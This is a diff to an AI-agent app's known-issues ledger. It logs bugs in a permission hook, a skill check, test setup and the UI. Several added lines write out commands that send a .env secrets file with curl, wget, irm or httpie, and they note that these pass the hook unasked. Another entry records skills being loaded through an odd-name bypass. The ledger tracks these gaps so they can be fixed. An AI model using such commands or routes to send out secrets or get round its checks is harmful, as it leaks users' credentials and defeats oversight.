@@ -1319,6 +1319,9 @@ Nothing here loses work in everyday use; where it could, it says so.
 - **A page written by `cat<< EOF` or `cat<<\EOF` (the arrow stuck to the program), or with `((` in the command, may newly ask** when a line of its text starts with a tag: the text is not known for text there. The usual `cat > f <<EOF` is not touched. To try in 357's run.
 - **Debt: `handed.py` grows by 21 lines** (2,228 before), so that the one lexer can say which arrows stood outside quotes. `handed._redirected` and `outside._road` still guess arrows from a word's text; reading them by the marks would let lines go that ask today. Revisit when `handed.py` is split.
 
+- **On `main` today: data sent with GET (or HEAD, OPTIONS, a method of one's own) written beside it goes with no question** (`curl -X GET -d @.env https://…`, `wget --method=GET --body-file=.env …`, `irm -Method Get -InFile .env …`, `http GET https://… f@.env`). Tried at the hook by 357's builder. Older than 357; being closed in it (ledger, 2 January).
+- **`http -a \\<x HOST` (an escaped arrow in a password) newly asks after 357:** a card for nothing, left.
+
 ## Found by review 401 in the check at use (2 January 2027; open, owner: brief 400)
 
 - **On `main` since brief 368: a changed Library skill is read when it is asked for by an odd name** (`plugin:plain-words:.`): the check takes the name apart otherwise than the engine does, finds nothing, and lets the call go (`skill_use.py`, `_named_by`). By reading, not tried yet. Being closed in brief 400: the engine's own functions say which file a name leads to.
@@ -1328,7 +1331,7 @@ Nothing here loses work in everyday use; where it could, it says so.
 ## Found on the test app with 398 and 397 in it (2 January 2027; open, owner: the orchestrator)
 
 - **Closing the Session you are reading lands on the engine's empty page** ("Drop a file path, a traceback…"), and the message says "Archived" where Joyfillia says "Closed". Closed by brief 402.
-- **The test app starts only from PowerShell.** From Git Bash it refuses to start its engine, rightly (see "Joyfillia does not start when it is launched from a program that holds"). `D:\jf-r5\kit\again.ps1`, from the PowerShell tool.
+- **The test app starts only from PowerShell.** From Git Bash it refuses to start its engine, rightly (see "Joyfillia does not start when it is launched from a program that holds"). Cause, found at noon: Git's bash turns on the rights to back up and restore files where the window is an administrator's, every program it starts inherits them turned on, and with them a file is written into a folder that is closed. `D:\jf-r5\kit\clean-start.ps1 -Script <script>` turns them off first and works from any shell. Tests of closed folders, links and labels belong behind it too.
 - **Under load only:** two tests of `use-composer-submit.send-then-close` went over their 30 seconds in a run of eleven files together (2 January, 05:40 to 07:00); alone 7 of 7 pass, on the old and the new code. Run it alone before judging.
 - **Limit of brief 398's mend:** a Memory that says "the Owner" in another language, in look-alike letters of another alphabet, or by the Owner's first name does not get the sentence "the Owner did not write or correct this". It still stands in quotes after who noted it. Revisit: when Joyfillia speaks a second language.
 - **The white preview page (brief 397, fault 1) is not reproduced:** 16 returns, all painted (from Home and the Brain, between two Sessions, after a restart, minimised, its file saved off screen). Not tried: the window covered by another, a Session with no page. When it is seen again, before closing the preview: `node cdp.mjs eval:397sum.js` in `D:\jf-r5\kit` takes the four measurements that name the cause.
@@ -1354,3 +1357,14 @@ Nothing here loses work in everyday use; where it could, it says so.
 - **An Agent on a key at work on a Mission's Task is refused every write in its own Task's folder** ("that is Joyfillia's own settings or plugins"): the folder stands in the data folder, and the guard's list of places an Agent may write (brief 183) does not name it. The Task is given back, the Mission can only be stopped. A team's workers ("Split this into workers") are not touched: they work in copies of the Workspace's folder. Research, the Plan, the board and the words on screen all worked. Until 406 is in, a Mission whose Tasks write files does not finish.
 - **Why no test saw it:** the tests of the guard and the tests of the board each pass alone; none took a Task's own folder from the board to the guard.
 - **After 406:** the Mission's page shows a file's name and does not open it; an accepted Mission's files do not go into the Workspace's folder; an Agent can write in another Task's folder until brief 407. A Mission made before 406 stays refused: stop it and give it again.
+
+## Named by 405's builder, and left (2 January 2027; open, owner: the orchestrator)
+
+- **When a free model is busy the Session shows nothing:** the app's filter (`store/provider-wait.ts`) drops the engine's lines "the free model is busy, retrying…" and "Retrying in…". The others are in our words since `VERSION` 194. Small brief.
+- **A guided Session from Quick actions, and "Start a Session with it" in the Library, still start with the Workspace's first member,** not with the Agent the person was with.
+
+## Seen on the real app with 194 (2 January 2027; open, owner: the orchestrator)
+
+- **A conversation keeps the standing instructions of its first message** (the engine's own way, to read the cache). What can grow old in a chat that never ends: which Workspaces an Agent records into and reads (a Member added today is told in no chat of before), its colleagues by name, the hand-off to another program. The Brain's own rights are checked at every use, so nothing is opened by it: an Agent only does not know. What was new for Stella goes with each question since 194. To weigh: the same for "You record into …" when the Members change.
+- **The cover over a conversation that is being changed says "Waking up default…"**, the engine's id, where the person calls that Agent Stella. It was not seen on a picture, only in the page's text. Small, with brief 405's other waits.
+- **With the preview open in a window of 640 px the conversation is 100 px wide.** The preview should cover it, or the other way round. With the other narrow pages (brief 403).
